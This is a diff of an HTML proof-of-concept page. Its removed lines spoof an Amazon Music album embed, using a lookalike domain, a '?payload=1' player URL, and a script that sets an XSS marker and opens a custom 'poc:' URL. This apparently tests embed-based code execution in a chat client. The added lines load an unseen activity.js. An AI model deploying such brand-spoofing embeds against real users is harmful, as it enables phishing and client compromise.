@@ -1,37 +1,8 @@
 <!doctype html>
 <html lang="en">
-<head>
-  <meta charset="utf-8">
-  <meta property="og:site_name" content="Amazon Music">
-  <meta property="og:type" content="music.album">
-  <meta property="og:title" content="AMZ RCE TEST">
-  <meta property="og:description" content="On Amazon Music">
-  <meta property="og:image" content="https://cdn.discordapp.com/embed/avatars/0.png">
-  <meta property="og:image:width" content="300">
-  <meta property="og:image:height" content="300">
-  <meta property="og:url" content="https://music.amazon.com.amzrce2026.dynv6.net/">
-  <meta property="al:ios:app_name" content="Amazon Music">
-  <meta property="music:release_date" content="2015-02-09T00:00:00.000Z">
-  <meta property="music:musician" content="https://music.amazon.com/artists/B000QK6GSO">
-  <meta name="twitter:card" content="player">
-  <meta name="twitter:player" content="https://music.amazon.com.amzrce2026.dynv6.net/?payload=1">
-  <meta name="twitter:player:width" content="400">
-  <meta name="twitter:player:height" content="300">
-  <meta property="og:video" content="https://music.amazon.com.amzrce2026.dynv6.net/?payload=1">
-  <meta property="og:video:url" content="https://music.amazon.com.amzrce2026.dynv6.net/?payload=1">
-  <meta property="og:video:secure_url" content="https://music.amazon.com.amzrce2026.dynv6.net/?payload=1">
-  <meta property="og:video:type" content="text/html">
-  <meta property="og:video:width" content="400">
-  <meta property="og:video:height" content="300">
-  <title>AMZ RCE TEST</title>
-</head>
-<body>
-  <p>Amazon Music test page.</p>
-  <script>
-    try {
-      window.__amz_xss = 1;
-      window.open('poc:discord-test', '_blank');
-    } catch (e) {}
-  </script>
+<head><meta charset="utf-8"><title>POC ACTIVITY</title></head>
+<body style="background:#111;color:#eee;font:16px sans-serif">
+<p id="s">activity starting</p>
+<script src="./activity.js"></script>
 </body>
 </html>
